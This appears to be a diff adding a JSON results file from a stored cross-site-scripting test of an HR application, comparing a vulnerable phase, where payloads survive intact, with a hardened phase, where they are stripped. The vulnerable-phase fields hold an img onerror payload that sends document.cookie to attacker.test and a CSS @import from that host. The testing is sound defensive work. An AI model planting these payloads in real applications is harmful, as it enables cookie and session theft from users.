@@ -1,0 +1,22 @@
+{
+  "generated_at": "2026-07-23T12:31:54.906Z",
+  "phases": {
+    "A_vulnerable": {
+      "disciplinary_payload": "Repeated lateness in Q2. <img src=x onerror=\"fetch('https://attacker.test/steal?c='+encodeURIComponent(document.cookie))\"> Manager notified.",
+      "disciplinary_stored_and_returned": "Repeated lateness in Q2. <img src=x onerror=\"fetch('https://attacker.test/steal?c='+encodeURIComponent(document.cookie))\"> Manager notified.",
+      "disciplinary_payload_survived_intact": true,
+      "task_payload": "Missed deadline on the Q2 report. <style>@import url('https://attacker.test/steal.css');</style> Escalated to HR.",
+      "task_stored_and_returned": "Missed deadline on the Q2 report. <style>@import url('https://attacker.test/steal.css');</style> Escalated to HR.",
+      "task_payload_survived_intact": true
+    },
+    "B_hardened": {
+      "disciplinary_sanitized_input": "Repeated lateness in Q2.  Manager notified.",
+      "disciplinary_stored_and_returned": "Repeated lateness in Q2.  Manager notified.",
+      "disciplinary_tags_stripped": true,
+      "task_sanitized_and_returned": "Missed deadline on the Q2 report.  Escalated to HR.",
+      "task_tags_stripped": true,
+      "task_css_import_removed": true
+    }
+  },
+  "pass": true
+}
